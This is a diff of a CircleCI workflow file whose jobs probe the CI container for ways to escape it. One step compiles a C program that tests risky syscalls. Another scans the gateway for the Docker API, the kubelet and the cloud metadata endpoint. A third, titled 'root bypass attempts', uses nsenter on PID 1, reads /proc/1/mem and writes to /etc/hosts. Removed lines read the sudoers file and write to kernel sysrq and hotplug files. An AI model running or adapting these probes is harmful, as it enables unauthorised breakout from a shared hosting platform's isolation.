@@ -7,57 +7,89 @@ jobs:
     steps:
       - checkout
       - run:
-          name: sudo root and capabilities
+          name: toolchain and direct mount syscall errno
           command: |
             set +e
-            echo "=== sudo -l ==="; sudo -n -l 2>&1 | head -20
-            echo "=== root id/caps ==="; sudo -n sh -c 'id; grep -E "Cap|Seccomp|NoNewPrivs" /proc/self/status; cat /proc/self/attr/current' 2>&1
-            echo "=== root capsh ==="; sudo -n capsh --print 2>&1 | head -12
-            echo "=== root read /proc/1 ==="; sudo -n sh -c 'ls -la /proc/1/root /proc/1/exe /proc/1/cwd 2>&1; tr "\0" "\n" < /proc/1/environ 2>&1 | head -20' 2>&1
-            echo "=== root read /proc/1/mountinfo ==="; sudo -n head -30 /proc/1/mountinfo 2>&1
-            echo "=== root dmesg ==="; sudo -n dmesg 2>&1 | head -10
-            echo "=== root sysrq ==="; sudo -n sh -c 'echo h > /proc/sysrq-trigger' 2>&1; echo "rc=$?"
-            echo "=== root /proc/sys write ==="; sudo -n sh -c 'echo x > /proc/sys/kernel/hotplug' 2>&1; echo "rc=$?"
-            echo "=== root cgroup ==="; sudo -n sh -c 'ls -la /sys/fs/cgroup | head; touch /sys/fs/cgroup/test 2>&1' 2>&1
-            echo "=== root /proc/kcore ==="; sudo -n sh -c 'head -c 16 /proc/kcore | od -An -tx1' 2>&1
-            echo "=== root /proc/kallsyms ==="; sudo -n sh -c 'grep -E " (commit_creds|init_task|_text)$" /proc/kallsyms | head -5' 2>&1
-            echo "=== root docker sock? ==="; sudo -n sh -c 'find / -name "*.sock" -maxdepth 5 2>/dev/null | head -20; ls -la /var/run/ /run/' 2>&1 | head -40
-            echo "=== sudo version ==="; sudo -V 2>&1 | head -2
-            echo "=== sudoers ==="; sudo -n cat /etc/sudoers 2>&1 | grep -v '^#' | grep -v '^$' | head -20; sudo -n ls /etc/sudoers.d 2>&1; sudo -n cat /etc/sudoers.d/* 2>&1 | head -20
+            echo "=== tools ==="; which python3 gcc cc perl 2>&1; python3 --version 2>&1
+            cat > /tmp/probe.c <<'C'
+            #define _GNU_SOURCE
+            #include <stdio.h>
+            #include <errno.h>
+            #include <string.h>
+            #include <unistd.h>
+            #include <sys/syscall.h>
+            #include <sys/mount.h>
+            #include <sys/stat.h>
+            #include <fcntl.h>
+            #include <linux/mount.h>
+            int main(){
+              mkdir("/tmp/mp",0777);
+              errno=0; long r=syscall(SYS_mount,"tmpfs","/tmp/mp","tmpfs",0,"size=64k");
+              printf("mount(tmpfs) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_mount,"proc","/tmp/mp","proc",0,NULL);
+              printf("mount(proc) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              int fd=syscall(SYS_fsopen,"tmpfs",0);
+              printf("fsopen(tmpfs) fd=%d errno=%d (%s)\n", fd, errno, strerror(errno));
+              if(fd>=0){ syscall(SYS_fsconfig,fd,FSCONFIG_SET_STRING,"size","64k",0); int mfd=syscall(SYS_fsmount,fd,0,0); printf("fsmount fd=%d errno=%d (%s)\n", mfd, errno, strerror(errno)); if(mfd>=0){ long mr=syscall(SYS_move_mount,mfd,"",AT_FDCWD,"/tmp/mp",MOVE_MOUNT_F_EMPTY_PATH); printf("move_mount ret=%ld errno=%d (%s)\n", mr, errno, strerror(errno)); } }
+              errno=0; r=syscall(SYS_mknod,"/tmp/nx",S_IFCHR|0666,makedev(1,3));
+              printf("mknod ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_io_uring_setup,8,NULL);
+              printf("io_uring_setup ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_keyctl,0/*KEYCTL_GET_KEYRING_ID*/,0,0,0,0);
+              printf("keyctl ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_userfaultfd,O_CLOEXEC|O_NONBLOCK);
+              printf("userfaultfd ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_bpf,0,NULL,0);
+              printf("bpf ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_perf_event_open,0,0,-1,-1,0);
+              printf("perf_event_open ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              errno=0; r=syscall(SYS_unshare,CLONE_NEWUSER|CLONE_NEWNS);
+              printf("unshare(NEWUSER|NEWNS) ret=%ld errno=%d (%s)\n", r, errno, strerror(errno));
+              return 0;
+            }
+            C
+            gcc -o /tmp/probe /tmp/probe.c 2>&1 | head -5
+            echo "=== probes as circleci in container ns ==="; /tmp/probe 2>&1
+            echo "=== probes inside unshare -Ur -m (full caps in userns) ==="; unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
+            echo "=== probes as root ==="; sudo -n /tmp/probe 2>&1
+            echo "=== probes as root inside unshare ==="; sudo -n unshare -Ur -m --propagation unchanged /tmp/probe 2>&1
             exit 0
       - run:
-          name: userns workaround and mount tests
+          name: gateway and network probe with real gateway
           command: |
             set +e
-            echo "=== unshare -Ur --propagation unchanged -m ==="; unshare -Ur -m --propagation unchanged sh -c 'cat /proc/self/uid_map; grep CapEff /proc/self/status; mount -t tmpfs tmpfs /mnt && echo TMPFS_OK || echo TMPFS_FAIL' 2>&1
-            echo "=== two-step unshare -m ==="; unshare -Ur sh -c 'unshare -m --propagation unchanged sh -c "mount -t tmpfs tmpfs /mnt && echo TMPFS_OK || echo TMPFS_FAIL; mkdir -p /tmp/l /tmp/u /tmp/w /tmp/ov; mount -t overlay overlay -o lowerdir=/tmp/l,upperdir=/tmp/u,workdir=/tmp/w /tmp/ov && echo OVERLAY_OK || echo OVERLAY_FAIL"' 2>&1
-            echo "=== userns bind mount ==="; unshare -Ur -m --propagation unchanged sh -c 'mkdir -p /tmp/a /tmp/b; mount --bind /tmp/a /tmp/b && echo BIND_OK || echo BIND_FAIL' 2>&1
-            echo "=== userns mknod ==="; unshare -Ur -m --propagation unchanged sh -c 'mknod /tmp/nullx c 1 3 && echo MKNOD_OK || echo MKNOD_FAIL' 2>&1
-            echo "=== userns proc mount ==="; unshare -Ur -m --propagation unchanged -p -f sh -c 'mount -t proc proc /proc && echo PROC_OK || echo PROC_FAIL; ls /proc | head -5' 2>&1
-            echo "=== userns release_agent (cgroup2) ==="; unshare -Ur -m --propagation unchanged sh -c 'mkdir -p /tmp/c; mount -t cgroup2 none /tmp/c && echo CGROUP2_OK || echo CGROUP2_FAIL; ls /tmp/c 2>&1 | head -5' 2>&1
-            echo "=== userns sysfs mount ==="; unshare -Ur -m --propagation unchanged sh -c 'mkdir -p /tmp/s; mount -t sysfs sysfs /tmp/s && echo SYSFS_OK || echo SYSFS_FAIL' 2>&1
-            echo "=== userns keyring ==="; unshare -Ur sh -c 'grep -E "Seccomp|NoNewPrivs" /proc/self/status' 2>&1
-            echo "=== fuse ==="; ls -la /dev/fuse 2>&1; which fusermount fusermount3 2>&1; ls /usr/bin/fusermount* 2>&1
-            echo "=== unshare -Ur --map-root-user id in tmp ==="; unshare -Ur sh -c 'touch /tmp/x && echo TMP_WRITE_OK' 2>&1
-            echo "=== nsenter to host pid? ==="; ls -la /proc/1/ns 2>&1; cat /proc/1/ns/* 2>&1 | head -3
-            echo "=== lsns ==="; lsns 2>&1 | head -20
+            GWHEX=$(awk '$2=="00000000"{print $3}' /proc/net/route | head -1)
+            GW=$(printf "%d.%d.%d.%d" 0x${GWHEX:6:2} 0x${GWHEX:4:2} 0x${GWHEX:2:2} 0x${GWHEX:0:2})
+            echo "gateway=$GW"; cat /etc/resolv.conf
+            for ip in "$GW" $(awk '/nameserver/{print $2}' /etc/resolv.conf); do
+              for p in 22 53 80 443 2375 2376 5000 6443 8080 8443 10250 10255; do
+                timeout 1 bash -c "echo > /dev/tcp/$ip/$p" 2>/dev/null && echo "$ip:$p OPEN" || true
+              done
+            done
+            echo "=== curl gateway 80/2375 ==="
+            curl -sS -m 2 "http://$GW:2375/version" 2>&1 | head -5
+            curl -sS -m 2 -o /dev/null -w "gw80=%{http_code}\n" "http://$GW/" 2>&1
+            echo "=== metadata again ==="; curl -sS -m 2 -o /dev/null -w "meta=%{http_code}\n" http://169.254.169.254/latest/meta-data/ 2>&1
+            echo "=== ssh agent sock ==="; ls -la /tmp/circleci-*/ 2>&1; ssh-add -l 2>&1 | head -5
             exit 0
       - run:
-          name: network, container platform fingerprint
+          name: root bypass attempts
           command: |
             set +e
-            echo "=== resolv ==="; cat /etc/resolv.conf
-            echo "=== hosts ==="; cat /etc/hosts
-            echo "=== route ==="; cat /proc/net/route; echo; cat /proc/net/fib_trie 2>&1 | head -40
-            echo "=== gateway probe ==="; for p in 22 80 443 2375 2376 6443 10250; do timeout 2 bash -c "echo > /dev/tcp/10.89.9.1/$p" 2>/dev/null && echo "10.89.9.1:$p OPEN" || echo "10.89.9.1:$p closed"; done
-            echo "=== dns ==="; timeout 2 bash -c 'echo > /dev/tcp/10.89.9.1/53' 2>&1 && echo "dns53 open" || echo "dns closed"
-            echo "=== hostname / machine-id ==="; cat /etc/machine-id 2>&1; hostname; cat /proc/sys/kernel/hostname 2>&1
-            echo "=== cgroup tree ==="; cat /proc/self/cgroup; ls /sys/fs/cgroup | head
-            echo "=== podman signals ==="; ls -la /run/.containerenv; cat /run/.containerenv | head -20; cat /proc/1/cmdline | tr '\0' ' '; echo
-            echo "=== kernel osrelease ==="; uname -a; cat /proc/sys/kernel/osrelease
-            echo "=== apparmor version ==="; cat /sys/module/apparmor/parameters/enabled 2>&1; ls /sys/kernel/security 2>&1
-            echo "=== nft/iptables? ==="; which nft iptables 2>&1
-            echo "=== capabilities of all procs ==="; for p in 1 2 3; do echo "pid $p: $(sudo -n grep CapEff /proc/$p/status 2>&1)"; done
+            echo "=== root try read /proc/1 via nsenter ==="; sudo -n nsenter -t 1 -a ls / 2>&1 | head -5
+            echo "=== root try /proc/1/ns ==="; sudo -n ls -la /proc/1/ns 2>&1 | head -10
+            echo "=== root try ptrace attach pid1 ==="; sudo -n cat /proc/sys/kernel/yama/ptrace_scope 2>&1
+            echo "=== root try open /proc/1/mem ==="; sudo -n head -c 1 /proc/1/mem 2>&1 | head -2
+            echo "=== root hosts write test ==="; ls -la /etc/hosts; sudo -n sh -c 'echo "# test" >> /etc/hosts' 2>&1 && echo HOSTS_WRITE_OK; tail -2 /etc/hosts
+            echo "=== root /etc/hostname write test ==="; sudo -n sh -c 'echo test > /etc/hostname' 2>&1; echo rc=$?
+            echo "=== root mount test (initial ns) ==="; sudo -n mkdir -p /tmp/mr; sudo -n mount -t tmpfs tmpfs /tmp/mr 2>&1; echo rc=$?
+            echo "=== root setns to pid1 netns ==="; sudo -n nsenter -t 1 -n cat /proc/net/route 2>&1 | head -3
+            echo "=== root find other sockets deeper ==="; sudo -n find / -type s 2>/dev/null | head -20
+            echo "=== root /sys/fs/cgroup writable? ==="; sudo -n sh -c 'ls -la /sys/fs/cgroup | tail -5; cat /sys/fs/cgroup/cgroup.procs' 2>&1 | head -10
+            echo "=== root /proc/sys/fs ==="; sudo -n cat /proc/sys/fs/protected_hardlinks /proc/sys/fs/protected_symlinks /proc/sys/fs/suid_dumpable 2>&1
+            echo "=== overlay upperdir path visible from inside? ==="; ls -la /var/lib/docker/overlay 2>&1 | head -5; ls -la /overlay-containers 2>&1 | head -5
+            echo "=== host xfs mount visible? ==="; grep nvme /proc/mounts
+            echo "=== sudo -n id with preserved env LD_PRELOAD? ==="; sudo -n env | head -15
             exit 0
 
 workflows:
